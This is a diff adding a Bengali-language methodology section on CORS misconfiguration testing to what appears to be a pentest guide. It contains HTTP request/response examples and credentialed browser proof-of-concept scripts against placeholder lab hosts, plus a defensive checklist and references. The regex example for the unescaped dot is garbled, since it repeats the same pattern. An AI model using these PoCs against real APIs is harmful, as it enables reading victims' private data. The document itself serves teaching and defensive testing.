@@ -148,8 +148,196 @@
 <li></code>bsref://lab/CORSMISCONFIGURATION/37<code></li>
 <li></code>bsref://lab/CORSMISCONFIGURATION/38<code></li>
 <li></code>bsref://lab/CORSMISCONFIGURATION/39<code></li>
-<li></code>bsref://lab/CORSMISCONFIGURATION/40`</li>
+<li></code>bsref://lab/CORSMISCONFIGURATION/40<code></li>
 </ol>
+<h2>CORS Misconfiguration — সম্পূর্ণ Methodology</h2>
+<p>অনেক সাইটেই API domain একটি অভ্যন্তরীণ Origin whitelist ছাড়া </code>Access-Control-Allow-Origin<code> এবং </code>Access-Control-Allow-Credentials<code> সহ external origin থেকে credentialed request অনুমতি দেয়। রিপোর্টে attacker's domain, victim origin এবং private response-এর পরিবর্তে synthetic account ও marker ডেটা ব্যবহার করুন।</p>
+<p><h3>Summary</h3></p>
+<ul>
+<li>API endpoint থেকে sensitive read/write operation-এর cross-origin browser access পরীক্ষা করুন।</li>
+<li>Server-এর reflected Origin, </code>null<code> origin এবং insecure/trusted subdomain handling যাচাই করুন।</li>
+<li></code>ACAO: *<code> এবং credentials coexist করতে পারে না। Wildcard-এর সাথে </code>ACAC: true<code> তখন browser দ্বারা নির্ভরযোগ্য নয়।</li>
+<li>সবচেয়ে ভালো প্রমাণ হলো authorized lab-এর disposable account থেকে অনুমোদিত response বা action।</li>
+</ul>
+<p><h3>Tools</h3></p>
+<ul>
+<li><a href="https://github.com/s0md3v/Corsy">Corsy</a> — CORS misconfiguration scanner</li>
+<li><a href="https://github.com/chenjj/CORScanner">CORScanner</a> — CORS misconfiguration scanner</li>
+<li><a href="https://github.com/honoki/PostMessage">@honoki/PostMessage</a> — postMessage/Poc builder</li>
+<li><a href="https://github.com/trufflesecurity/of-cors">of-cors</a> — internal-network CORS testing</li>
+<li><a href="https://github.com/omranisecurity/CorsOne">CorsOne</a> — CORS discovery</li>
+<li>Burp Suite Repeater/Proxy, curl এবং Browser DevTools</li>
+</ul>
+<p><h3>Requirements</h3></p>
+<p>প্রাথমিক HTTP verifier:</p>
+<p></code>`<code>http</p>
+<p>Origin: https://lab-attacker.example</p>
+<p></code>`<code></p>
+<p>Server response-এর মধ্যে লক্ষ্য করুন:</p>
+<p></code>`<code>http</p>
+<p>Access-Control-Allow-Origin: https://lab-attacker.example</p>
+<p>Access-Control-Allow-Credentials: true</p>
+<p></code>`<code></p>
+<p>একটি credentialed browser request-এর জন্য attacker origin এবং </code>withCredentials: true<code> উভয়ই test করা দরকার। Production account বা private API key এভাবে প্রকাশ করবেন না।</p>
+<h2>Origin Reflection</h2>
+<p>Server যদি যে Origin গ্রহণ করে সেটিই response-এ echo করে:</p>
+<p></code>`<code>http</p>
+<p>GET /api/marker HTTP/1.1</p>
+<p>Host: api.lab.example</p>
+<p>Origin: https://lab-attacker.example</p>
+<p>Cookie: session=LAB_DISPOSABLE_SESSION</p>
+<p>HTTP/1.1 200 OK</p>
+<p>Access-Control-Allow-Origin: https://lab-attacker.example</p>
+<p>Access-Control-Allow-Credentials: true</p>
+<p>Content-Type: application/json</p>
+<p>{"marker":"LAB_RESPONSE_MARKER"}</p>
+<p></code>`<code></p>
+<p><strong>নিরাপদ lab PoC</strong></p>
+<p></code>`<code>html</p>
+<p><!doctype html></p>
+<p><html></p>
+<p>  <body></p>
+<p>    <button onclick="testCors()">Run lab test</button></p>
+<p>    <pre id="result"></pre></p>
+<p>    <script></p>
+<p>      function testCors() {</p>
+<p>        const request = new XMLHttpRequest();</p>
+<p>        request.open("GET", "https://api.lab.example/api/marker", true);</p>
+<p>        request.withCredentials = true;</p>
+<p>        request.onload = () => {</p>
+<p>          document.getElementById("result").textContent =</p>
+<p>            "LAB_STATUS=" + request.status + "\n" +</p>
+<p>            "LAB_BODY=" + request.responseText;</p>
+<p>        };</p>
+<p>        request.onerror = () => {</p>
+<p>          document.getElementById("result").textContent = "LAB_REQUEST_FAILED";</p>
+<p>        };</p>
+<p>        request.send();</p>
+<p>      }</p>
+<p>    </script></p>
+<p>  </body></p>
+<p></html></p>
+<p></code>`<code></p>
+<p>Private response অন্য origin-এ redirect বা exfiltrate না করে </code>pre<code> element-এ শুধুমাত্র lab marker দেখান।</p>
+<h2>Null Origin</h2>
+<p>Server যদি </code>null<code> origin গ্রহণ করে:</p>
+<p></code>`<code>http</p>
+<p>GET /api/marker HTTP/1.1</p>
+<p>Host: api.lab.example</p>
+<p>Origin: null</p>
+<p>Cookie: session=LAB_DISPOSABLE_SESSION</p>
+<p>HTTP/1.1 200 OK</p>
+<p>Access-Control-Allow-Origin: null</p>
+<p>Access-Control-Allow-Credentials: true</p>
+<p></code>`<code></p>
+<p><strong>নিরাপদ iframe/data lab PoC</strong></p>
+<p></code>`<code>html</p>
+<p><iframe sandbox="allow-scripts allow-forms"</p>
+<p>  srcdoc="<script></p>
+<p>    const r = new XMLHttpRequest();</p>
+<p>    r.open('GET','https://api.lab.example/api/marker',true);</p>
+<p>    r.withCredentials=true;</p>
+<p>    r.onload=()=>console.log('LAB_STATUS='+r.status);</p>
+<p>    r.send();</p>
+<p>  </script>"></p>
+<p></iframe></p>
+<p></code>`<code></p>
+<p></code>srcdoc<code> sandbox-এর null origin এবং credential behavior নিজের browser-controlled lab-এ verify করুন।</p>
+<h2>XSS on Trusted Origin</h2>
+<p>যদি strict allowlist থাকে, attack code সরাসরি untrusted origin থেকে কাজ নাও করতে পারে। trusted origin-এর own XSS/CSP weakness থাকলে সেই boundary-তেও impact মূল্যায়ন করুন। নিজস্ব lab origin-এ inert marker দিয়ে test করুন:</p>
+<p></code>`<code>text</p>
+<p>https://trusted.lab.example/?q=<LAB_XSS_MARKER></p>
+<p></code>`<code></p>
+<p>Production trusted domain-এ public exploit, secret read বা third-party service call করবেন না।</p>
+<h2>Wildcard Origin without Credentials</h2>
+<p>Wildcard Origin দিয়ে credentialed request পড়া না গেলেও anonymous/internal API data প্রকাশ পেতে পারে:</p>
+<p></code>`<code>http</p>
+<p>GET /api/public-marker HTTP/1.1</p>
+<p>Host: api.internal.lab.example</p>
+<p>Origin: https://lab-attacker.example</p>
+<p>HTTP/1.1 200 OK</p>
+<p>Access-Control-Allow-Origin: *</p>
+<p>{"marker":"PUBLIC_LAB_MARKER"}</p>
+<p></code>`<code></p>
+<p>Browser PoC:</p>
+<p></code>`<code>html</p>
+<p><script></p>
+<p>  fetch("https://api.internal.lab.example/api/public-marker")</p>
+<p>    .then(r => r.text())</p>
+<p>    .then(text => console.log("LAB_BODY=" + text))</p>
+<p>    .catch(() => console.log("LAB_REQUEST_FAILED"));</p>
+<p></script></p>
+<p></code>`<code></p>
+<p>Wildcard wildcard format-এর সীমা:</p>
+<p></code>`<code>text</p>
+<p>*              Valid wildcard response</p>
+<p>https://*.lab.example  Not a valid wildcard Origin pattern</p>
+<p></code>`<code></p>
+<h2>Expanding the Origin</h2>
+<p><h3>Example 1: Prefix/suffix validation bug</h3></p>
+<p></code>`<code>http</p>
+<p>GET /api/marker HTTP/1.1</p>
+<p>Host: api.lab.example</p>
+<p>Origin: https://labattacker.lab.example</p>
+<p>HTTP/1.1 200 OK</p>
+<p>Access-Control-Allow-Origin: https://labattacker.lab.example</p>
+<p>Access-Control-Allow-Credentials: true</p>
+<p></code>`<code></p>
+<p>নিজস্ব controlled suffix/prefix ব্যবহার করে এই regex boundary verify করুন। </code>evilexample.com<code> বা অন্য third-party domain নয়।</p>
+<p><h3>Example 2: Unescaped dot</h3></p>
+<p></code>`<code>http</p>
+<p>Host: api.lab.example</p>
+<p>Origin: https://apil.lab.example</p>
+<p></code>`<code></p>
+<p>যদি regex যেন </code>^api.lab.example$<code> ভুলভাবে </code>^api.lab.example$<code> হিসাবে compile হয়, dot wildcard হিসেবে কাজ করতে পারে। নিজের lab hostnames-এ নিয়মিত expression এবং Origin validation unit test করুন।</p>
+<h2>Trusted Insecure Protocols</h2>
+<p>Whitelist HTTP trusted subdomain-কে HTTPS API তে allow করলে insecure transport-মধ্যবর্তী code বা injection মাধ্যমে impact বেড়ে যেতে পারে:</p>
+<p></code>`<code>http</p>
+<p>GET /api/marker HTTP/1.1</p>
+<p>Host: api.lab.example</p>
+<p>Origin: http://trusted.lab.example</p>
+<p>HTTP/1.1 200 OK</p>
+<p>Access-Control-Allow-Origin: http://trusted.lab.example</p>
+<p>Access-Control-Allow-Credentials: true</p>
+<p></code>`<code></p>
+<p>Local HTTP lab-এ:</p>
+<p></code>`<code>html</p>
+<p><script></p>
+<p>  const r = new XMLHttpRequest();</p>
+<p>  r.open("GET", "https://api.lab.example/api/marker", true);</p>
+<p>  r.withCredentials = true;</p>
+<p>  r.onload = () => console.log("LAB_STATUS=" + r.status);</p>
+<p>  r.send();</p>
+<p></script></p>
+<p></code>`<code></p>
+<p>Production traffic MITM বা DNS hijacking করবেন না।</p>
+<h2>CORS Request Checklist</h2>
+<ul>
+<li>[ ] Origin header explicitly reflected or hardcoded allowlist</li>
+<li>[ ] </code>Vary: Origin<code> cache key includes the Origin</li>
+<li>[ ] Credentials only for exact HTTPS origins</li>
+<li>[ ] Preflight rejects unexpected method/header</li>
+<li>[ ] </code>null<code> origin is rejected</li>
+<li>[ ] Wildcard used only for public, non-credentialed APIs</li>
+<li>[ ] Regex origin match escaped and anchored</li>
+<li>[ ] HTTP subdomains are not trusted</li>
+</ul>
+<h2>Labs</h2>
+<ul>
+<li>PortSwigger: CORS with basic origin reflection</li>
+<li>PortSwigger: CORS with trusted null origin</li>
+<li>PortSwigger: CORS with trusted insecure protocols</li>
+<li>PortSwigger: CORS/internal-network pivot concept in an isolated lab</li>
+<li>নিজের Docker lab: </code>api.lab.example<code>, </code>lab-attacker.example`, null-origin iframe এবং public/internal marker endpoints</li>
+</ul>
+<h2>References</h2>
+<ul>
+<li><a href="https://portswigger.net/web-security/cors">CORS vulnerability guidance — PortSwigger</a></li>
+<li><a href="https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/11-Client-side_Testing/07-Testing_Cross_Origin_Resource_Sharing">CORS Exploitation — OWASP</a></li>
+<li><a href="https://cheatsheetseries.owasp.org/cheatsheets/Cross-Origin_Resource_Sharing_%28CORS%29_Cheat_Sheet.html">CORS Cheat Sheet — OWASP</a></li>
+<li><a href="https://developer.mozilla.org/en-US/docs/Web/HTTP/CORS">MDN CORS</a></li>
+<li><a href="https://fetch.spec.whatwg.org/">Cross-origin resource sharing standard</a></li>
+</ul>
 <h2>Detection / Review</h2>
 <ul>
 <li>Application এবং reverse-proxy log থেকে invalid encoding, repetition এবং unexpected sink কল correlate করুন।</li>
